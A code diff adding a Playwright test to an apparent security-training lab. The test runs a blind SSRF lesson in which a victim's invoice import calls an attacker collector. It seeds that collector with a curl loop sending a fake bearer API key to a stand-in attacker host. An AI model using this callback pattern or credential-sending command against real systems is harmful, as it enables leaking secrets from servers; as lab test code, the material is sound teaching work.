@@ -1,6 +1,6 @@
 import { expect, test } from "@playwright/test";
 import type { Page } from "@playwright/test";
-import { ORIGINS, compose, waitHealthy } from "../stack/helpers.ts";
+import { ORIGINS, compose, inAttacker, resetA10, waitHealthy } from "../stack/helpers.ts";
 import { copyFigure } from "../../presenter/src/content/guide.ts";
 import { loadCatalog } from "../../presenter/src/content/load.ts";
 import { openMailboxInVictim } from "./mailbox.ts";
@@ -413,5 +413,70 @@ test("C on the Demo copies each lesson's payload fence", async ({ page, context 
 for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
   test(`a victim-mail fence opens the mailbox in the Victim pane, signs in with a victim fence, the inbox shows a mail the portal sent, the address bar shows the mail URL, and the page fits at ${width}×${height}`, async ({ page }) => {
     await openMailboxInVictim(page, { width, height });
+  });
+}
+
+// D2: the out-of-band callbacks page. Anna's import in the Victim pane makes the fetch worker call the
+// attacker; an attacker-web fence `loot/oob` (added here with the markup the server renders, as above)
+// then opens the collector's callbacks of the mode in the Victim pane. 19 callbacks shaped like the
+// lesson's own (its path, the worker's curl User-Agent, the Ledgerly key) sent first fill the page to
+// its 20 rows, and it still fits.
+const BLIND_FENCES = LESSONS.find((v) => v.meta.id === "ssrf-blind-callback")!;
+for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
+  test(`Open in Victim on loot/oob shows the callback the import just sent, and fits at ${width}×${height}`, async ({ page }) => {
+    test.setTimeout(120_000);
+    await resetA10();
+    const seed = await inAttacker([`for i in $(seq 10 28); do curl -s -m 5 -o /dev/null -H 'Authorization: Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL' http://198.51.100.20:8000/oob/vulnerable/NV-2026-00$i.pdf; done`]); // secret-scan:allow (the lesson's fake key)
+    expect(seed.code, seed.stderr).toBe(0);
+    const victim = BLIND_FENCES.guide.filter((s) => s.where === "victim").map((s) => s.text);
+    const [user, secret, source] = victim;
+    expect(source).toBe("http://198.51.100.20:8000/oob/vulnerable/NV-2026-0042.pdf");
+    await page.setViewportSize({ width, height });
+    await page.goto("/v/ssrf-blind-callback?step=2");
+    await page.evaluate(() => window.scrollTo(0, document.querySelector(".victim-panel")!.getBoundingClientRect().top + window.scrollY - 16));
+    const frame = page.frameLocator("iframe[data-victim]");
+    await frame.locator("input[name=customer]").fill(user!);
+    await frame.locator("input[name=secret]").fill(secret!);
+    await frame.locator("button[type=submit]").click();
+    await expect(frame.locator("h1")).toContainText("Import a supplier invoice");
+    await frame.locator("input[name=source]").fill(source!);
+    await frame.locator("button[type=submit]").click();
+    await expect(frame.locator("p.notice")).toHaveText("Thanks. We will import the invoice in a few minutes.");
+
+    await page.locator("article[data-deck] .prose").first().evaluate((prose) => {
+      const fig = document.createElement("figure");
+      fig.className = "cmd";
+      fig.dataset["where"] = "attacker-web";
+      fig.dataset["test"] = "loot/oob";
+      const pre = document.createElement("pre");
+      const code = document.createElement("code");
+      code.textContent = "loot/oob\n";
+      pre.append(code);
+      const cap = document.createElement("figcaption");
+      const b = document.createElement("button");
+      b.type = "button";
+      b.setAttribute("data-open-attacker", "");
+      b.textContent = "Open in Victim";
+      cap.append(b);
+      fig.append(pre, cap);
+      prose.prepend(fig);
+    });
+    const url = `${ORIGINS.collector}/loot/oob/vulnerable`;
+    // The worker's job runs after the answer: the page refreshes every 3 s, so the line shows up on its own.
+    await page.locator('figure[data-test="loot/oob"] button[data-open-attacker]').click();
+    await expect(page.locator("iframe[data-victim]")).toHaveAttribute("src", url);
+    const first = frame.locator("tbody tr").first();
+    await expect(first.locator("td").nth(2)).toHaveText("/oob/vulnerable/NV-2026-0042.pdf", { timeout: 20_000 });
+    await expect(first.locator("td").nth(3)).toHaveText("198.51.100.10");
+    await expect(first.locator("td mark")).toHaveText("Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL"); // secret-scan:allow (the lesson's fake key)
+    await expect(frame.locator("tbody tr")).toHaveCount(20);
+    await expect(frame.locator("h1")).toHaveText("Callbacks · vulnerable");
+    await expect(page.locator("[data-victim-address]")).toHaveText(url);
+    // A light page, like the targets.
+    expect(await frame.locator("body").evaluate((el) => getComputedStyle(el).backgroundColor)).toBe("rgb(255, 255, 255)");
+    const overflow = await frame.locator("html").evaluate((el) => ({ down: el.scrollHeight - el.clientHeight, across: el.scrollWidth - el.clientWidth }));
+    expect(overflow.across, "no sideways scroll").toBeLessThanOrEqual(0);
+    expect(overflow.down, "20 rows fit").toBeLessThanOrEqual(0);
+    await resetA10();
   });
 }
